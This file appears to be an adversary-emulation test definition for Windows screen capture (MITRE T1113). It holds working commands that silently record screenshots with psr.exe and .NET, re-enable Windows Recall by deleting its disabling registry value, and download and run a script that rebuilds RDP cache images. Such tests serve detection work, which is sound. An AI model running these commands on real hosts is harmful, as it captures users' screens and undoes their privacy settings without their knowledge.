@@ -1,0 +1,102 @@
+technique_id: T1113
+name: Screen Capture
+platform: windows
+tests:
+- name: Windows Screencapture
+  description: Use Psr.exe binary to collect screenshots of user display. Test will
+    do left mouse click to simulate user behaviour
+  command: 'cmd /c start /b psr.exe /start /output #{output_file} /sc 1 /gui 0 /stopevent
+    12
+
+    Add-Type -MemberDefinition ''[DllImport("user32.dll")] public static extern void
+    mouse_event(int flags, int dx, int dy, int cButtons, int info);'' -Name U32 -Namespace
+    W;
+
+    [W.U32]::mouse_event(0x02 -bor 0x04 -bor 0x01, 0, 0, 0, 0);
+
+    cmd /c "timeout #{recording_time} > NULL && psr.exe /stop"
+
+    '
+  cleanup: 'rm #{output_file} -ErrorAction Ignore
+
+    '
+  input_arguments:
+    output_file:
+      description: Output file path
+      type: path
+      default: c:\temp\T1113_desktop.zip
+    recording_time:
+      description: Time to take screenshots
+      type: integer
+      default: '5'
+- name: Windows Screen Capture (CopyFromScreen)
+  description: 'Take a screen capture of the desktop through a call to the [Graphics.CopyFromScreen]
+    .NET API.
+
+    [Graphics.CopyFromScreen]: https://docs.microsoft.com/en-us/dotnet/api/system.drawing.graphics.copyfromscreen'
+  command: 'Add-Type -AssemblyName System.Windows.Forms
+
+    $screen = [Windows.Forms.SystemInformation]::VirtualScreen
+
+    $bitmap = New-Object Drawing.Bitmap $screen.Width, $screen.Height
+
+    $graphic = [Drawing.Graphics]::FromImage($bitmap)
+
+    $graphic.CopyFromScreen($screen.Left, $screen.Top, 0, 0, $bitmap.Size)
+
+    $bitmap.Save("#{output_file}")
+
+    '
+  cleanup: 'Remove-Item #{output_file} -ErrorAction Ignore
+
+    '
+  input_arguments:
+    output_file:
+      description: Path where captured results will be placed
+      type: path
+      default: $env:TEMP\T1113.png
+- name: Windows Recall Feature Enabled - DisableAIDataAnalysis Value Deleted
+  description: "Detects the enabling of the Windows Recall feature via registry manipulation.\
+    \ Windows Recall can be enabled by deleting the existing \"DisableAIDataAnalysis\"\
+    \ registry value. Adversaries may enable Windows Recall as part of post-exploitation\
+    \ discovery and collection activities. This rule assumes that Recall is already\
+    \ explicitly disabled on the host, and subsequently enabled by the adversary.\
+    \ \n- https://learn.microsoft.com/en-us/windows/client-management/manage-recall\n\
+    - https://learn.microsoft.com/en-us/windows/client-management/mdm/policy-csp-windowsai#disableaidataanalysis"
+  command: 'reg add "HKEY_CURRENT_USER\Software\Policies\Microsoft\Windows\WindowsAI"
+    /v DisableAIDataAnalysis /t REG_DWORD /d 0 /f
+
+    reg delete "HKEY_CURRENT_USER\Software\Policies\Microsoft\Windows\WindowsAI" /v
+    DisableAIDataAnalysis /f
+
+    '
+  cleanup: 'reg add "HKEY_CURRENT_USER\Software\Policies\Microsoft\Windows\WindowsAI"
+    /v DisableAIDataAnalysis /t REG_DWORD /d 1 /f
+
+    '
+  input_arguments: {}
+- name: RDP Bitmap Cache Extraction via bmc-tools
+  description: 'Simulates an attacker extracting the RDP bitmap cache using the ANSSI
+    "bmc-tools.py" script.
+
+    This test requires valid RDP bitmap cache files to exist on the system (usually
+    created after an outgoing RDP connection is made).'
+  command: "$url = 'https://raw.githubusercontent.com/ANSSI-FR/bmc-tools/master/bmc-tools.py'\n\
+    $toolsDir = \"$env:TEMP\\bmc-tools.py\"\n \n# create output directory\nNew-Item\
+    \ -ItemType Directory -Path #{output_dir} -Force | Out-Null\n\n# python script\
+    \ download\n& curl.exe -L $url --output $toolsDir\n \n# execution step\nif (Test-Path\
+    \ $toolsDir) { python $toolsDir -s \"#{cache_path}\" -d #{output_dir} -b }\n"
+  cleanup: 'Remove-Item "$env:TEMP\bmc-tools.py" -ErrorAction SilentlyContinue
+
+    Remove-Item #{output_dir} -Recurse -Force -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    cache_path:
+      description: Path to the RDP Cache directory or specific .bmc file
+      type: path
+      default: $env:LOCALAPPDATA\Microsoft\Terminal Server Client\Cache
+    output_dir:
+      description: Directory to save reconstructed images
+      type: path
+      default: $env:TEMP\rdp_screens
